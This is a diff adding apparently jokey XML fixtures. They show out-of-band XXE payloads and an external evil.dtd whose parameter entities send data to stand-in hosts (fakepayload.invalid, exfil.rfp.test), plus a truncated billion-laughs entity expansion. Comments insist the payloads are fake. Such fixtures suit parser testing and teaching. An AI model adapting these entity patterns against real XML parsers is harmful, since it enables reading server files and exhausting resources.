@@ -1,0 +1,25 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!-- OOB XXE... to a domain that will never resolve. Classic Real Fake Payload. -->
+<!DOCTYPE rfp [<!ENTITY % xxe SYSTEM "http://fakepayload.invalid/evil.dtd">%xxe;]>
+<door>This DTD lives at fakepayload.invalid. Which is... invalid. By definition.</door>
+
+--- evil.dtd (would be hosted on attacker server, if this were real. its not.) ---
+<!ENTITY % file "This is not /etc/passwd. This is a string that says its not /etc/passwd.">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://fakepayload.invalid/?data=lol-nothing'>">
+%eval;
+%exfil;
+
+<?xml version="1.0" encoding="UTF-8"?>
+<!-- DNS OOB to a reserved TLD. IANA says .invalid never resolves. We agree. -->
+<!DOCTYPE rfp [<!ENTITY % xxe SYSTEM "http://exfil.rfp.test/still-fake">%xxe;]>
+<door>Exfiltrating data to: nowhere. Amount exfiltrated: nothing.</door>
+
+<?xml version="1.0" encoding="UTF-8"?>
+<!-- The billion laughs of disappointment -->
+<!DOCTYPE rfp [
+  <!ENTITY ha "ha">
+  <!ENTITY ha2 "&ha;&ha;">
+  <!ENTITY ha3 "&ha2;&ha2;">
+  <!ENTITY laugh "The only thing expanding here is your realization this is fake.">
+]>
+<door>&laugh;</door>
